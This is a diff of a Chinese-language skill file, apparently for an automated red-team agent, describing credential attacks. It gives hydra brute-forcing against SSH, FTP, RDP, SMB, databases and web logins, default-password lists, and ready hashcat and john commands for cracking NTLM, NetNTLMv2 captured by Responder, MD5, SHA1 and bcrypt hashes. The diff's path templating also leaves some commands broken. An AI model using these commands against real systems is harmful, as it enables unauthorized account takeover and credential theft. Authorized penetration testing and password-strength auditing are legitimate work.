@@ -3,8 +3,16 @@ name: credential-attack
 description: 凭据攻击：在线弱口令爆破（hydra）与离线哈希破解（hashcat/john），覆盖 SSH/FTP/RDP/SMB/数据库/Web 后台
 whenToUse: 发现登录入口（Web 后台/SSH/FTP/RDP/SMB/MySQL/MSSQL/Redis）需要试口令；或已拿到哈希/密文需要还原明文
 role: exploit
+phase: post
 enabled: true
+caps: [hashcat.version, hashcat.crack]
+asserts:
+  - bin: hashcat
 ---
+
+> **路径写法（v2）**：本机工具一律写 `{{bin:名字}}`，目录写 `{{dir:名字}}`，由 runner 从
+> `config.json` 解析；外置机（VPS/目标）的地址写 `{{REDTEAM_VPS_HOST}}` 这类令牌，由 `config.env` 注入。
+> 目标机上执行的路径（`/bin/sh`、`/etc/passwd`）保持原样，并在该行注明 `[target]`。
 
 # 凭据攻击（在线爆破 + 离线破解）
 
@@ -16,12 +24,12 @@ enabled: true
 
 | 工具 | 路径 | 版本 | 用途 |
 | --- | --- | --- | --- |
-| **hydra** | `/usr/bin/hydra` | 9.7 | 在线爆破，覆盖 50+ 协议 |
-| **hashcat** | `/usr/bin/hashcat` | 7.1.2 | 离线哈希破解（GPU/CPU） |
-| **john** | `/usr/sbin/john` | — | 离线破解（自动识别格式，配置简单） |
+| **hydra** | `{{bin:hydra}}` | 9.7 | 在线爆破，覆盖 50+ 协议 |
+| **hashcat** | `{{bin:hashcat}}` | 7.1.2 | 离线哈希破解（GPU/CPU） |
+| **john** | `{{bin:john}}` | — | 离线破解（自动识别格式，配置简单） |
 
-字典：`/usr/share/wordlists/`（含 `rockyou.txt` 需 gunzip）、`/usr/share/seclists/Passwords/`。
-**没有 rockyou 时先解压**：`sudo gunzip /usr/share/wordlists/rockyou.txt.gz`（需授权，没有就换 seclists 里的）。
+字典：`{{dir:wordlists}}/`（含 `rockyou.txt` 需 gunzip）、`{{dir:wordlists}}/`。
+**没有 rockyou 时先解压**：`sudo gunzip {{dir:wordlists}}/`（需授权，没有就换 seclists 里的）。
 
 ## 一、在线爆破（hydra）
 
@@ -76,7 +84,7 @@ hydra -L users.txt -P pass.txt -s 443 -S target.example.com http-post-form \
    用 `redteam_asset_query` 里的 title/单位信息现造。
 2. **默认口令字典**：产品默认口令（`admin/admin`、`tomcat/tomcat`、`weblogic/weblogic1`、`sa/sa`），
    参考 nuclei 模板 `http/default-logins/`（307 个），**先查 `redteam_poc_search`**。
-3. **常见弱口令 TOP**：`/usr/share/seclists/Passwords/Common-Credentials/` 下的 10-million / top-100 等。
+3. **常见弱口令 TOP**：`{{dir:wordlists}}/` 下的 10-million / top-100 等。
 4. 通用大字典（rockyou）放最后——慢且噪声大。
 
 ### 用户名从哪来
@@ -93,28 +101,28 @@ hydra -L users.txt -P pass.txt -s 443 -S target.example.com http-post-form \
 hashcat --identify hashes.txt
 
 # 2) NTLM（Windows）
-hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -O -w 3
+hashcat -m 1000 hashes.txt {{dir:wordlists}}/ -O -w 3
 
 # 3) NetNTLMv2（Responder 抓到的）
-hashcat -m 5600 hashes.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 5600 hashes.txt {{dir:wordlists}}/
 
 # 4) MD5 / SHA1（Web 应用库）
-hashcat -m 0 hashes.txt /usr/share/wordlists/rockyou.txt
-hashcat -m 100 hashes.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 0 hashes.txt {{dir:wordlists}}/
+hashcat -m 100 hashes.txt {{dir:wordlists}}/
 
 # 5) bcrypt（WordPress / PHP）
-hashcat -m 3200 hashes.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 3200 hashes.txt {{dir:wordlists}}/
 
 # 6) 加规则（用规则把字典放大 10 倍，性价比最高）
-hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+hashcat -m 1000 hashes.txt {{dir:wordlists}}/ -r {{dir:hashcatRules}}/best64.rule
 
 # 7) 掩码爆破（已知口令策略，如 8 位数字 + 大写字母）
 hashcat -m 1000 hashes.txt -a 3 '?u?l?l?l?l?d?d?d?d'
 ```
 
 ```bash
-# john：格式识别省事，配置在 ~/.john/john.conf
-john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+# john：格式识别省事，配置在 {{dir:john}}/john.conf
+john --wordlist={{dir:wordlists}}/ hashes.txt
 john --show hashes.txt
 ```
 
